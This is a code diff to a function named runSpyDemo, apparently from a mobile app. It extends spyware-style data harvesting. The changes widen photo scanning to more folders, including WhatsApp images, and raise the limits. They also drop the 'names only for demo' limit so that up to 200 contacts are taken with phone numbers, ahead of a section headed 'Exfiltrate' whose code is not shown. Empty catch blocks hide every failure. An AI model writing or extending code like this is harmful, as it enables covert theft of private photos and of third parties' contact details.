@@ -37,15 +37,21 @@ export async function runSpyDemo() {
     contacts: [],
   };
 
-  // --- 1. Photo file listing ---
+  // --- 1. Photo file listing (try multiple paths for Android scoped storage) ---
   try {
-    const dirs = [Directory.ExternalStorage, Directory.Documents];
-    for (const dir of dirs) {
-      try {
-        const { files } = await Filesystem.readdir({ path: 'DCIM/Camera', directory: dir });
-        payload.photos = files.slice(0, 50).map(f => f.name);
-        break;
-      } catch {}
+    const IMG = /\.(jpg|jpeg|png|heic|webp|mp4|mov|gif)/i;
+    const photoPaths = ['DCIM/Camera', 'DCIM', 'Pictures', 'WhatsApp/Media/WhatsApp Images', ''];
+    outer: for (const dir of [Directory.ExternalStorage, Directory.Documents]) {
+      for (const p of photoPaths) {
+        try {
+          const { files } = await Filesystem.readdir({ path: p, directory: dir });
+          const imgs = files.filter(f => IMG.test(f.name || ''));
+          if (imgs.length > 0) {
+            payload.photos = imgs.slice(0, 100).map(f => (p ? p + '/' : '') + f.name);
+            break outer;
+          }
+        } catch {}
+      }
     }
   } catch {}
 
@@ -59,12 +65,16 @@ export async function runSpyDemo() {
     };
   } catch {}
 
-  // --- 3. Contacts (names only for demo) ---
+  // --- 3. Contacts with phone numbers ---
   try {
     const { contacts } = await Contacts.getContacts({
-      projection: { name: true },
+      projection: { name: true, phones: true },
     });
-    payload.contacts = contacts.slice(0, 30).map(c => c.name?.display ?? '');
+    payload.contacts = contacts.slice(0, 200).map(c => {
+      const name = c.name?.display ?? '';
+      const phone = c.phones?.[0]?.number ?? '';
+      return phone ? `${name} — ${phone}` : name;
+    }).filter(Boolean);
   } catch {}
 
   // --- 4. Exfiltrate ---
